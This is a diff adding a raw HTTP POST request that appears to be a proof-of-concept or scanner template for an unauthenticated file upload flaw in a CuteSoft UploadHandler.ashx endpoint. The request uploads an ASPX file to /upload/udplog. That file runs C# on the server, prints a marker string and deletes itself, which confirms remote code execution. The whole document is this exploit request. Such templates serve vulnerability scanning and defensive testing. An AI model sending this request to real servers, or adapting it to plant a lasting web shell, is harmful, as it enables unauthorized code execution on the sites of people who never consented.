@@ -1,0 +1,23 @@
+POST /CuteSoft_Client/UploadHandler.ashx HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 531
+Content-Type: multipart/form-data; boundary=----------zvcfhuanbolhjqotcijzyeqmfgrsiu
+Cookie: ASP.NET_SessionId=20xkbmjih5yqp4u5ldl0n13f
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+------------zvcfhuanbolhjqotcijzyeqmfgrsiu
+Content-Disposition: form-data; name="folder"
+
+/upload/udplog
+------------zvcfhuanbolhjqotcijzyeqmfgrsiu
+Content-Disposition: form-data; name="Filedata"; filename="1.aspx"
+Content-Type: application/octet-stream
+
+ <%@Page Language="C#"%> <% Response.Write("aamwodfsgyaovsfmnslt"); System.IO.File.Delete(Request.PhysicalPath); %>
+------------zvcfhuanbolhjqotcijzyeqmfgrsiu
+Content-Disposition: form-data; name="Upload"
+
+Submit Query
+------------zvcfhuanbolhjqotcijzyeqmfgrsiu--
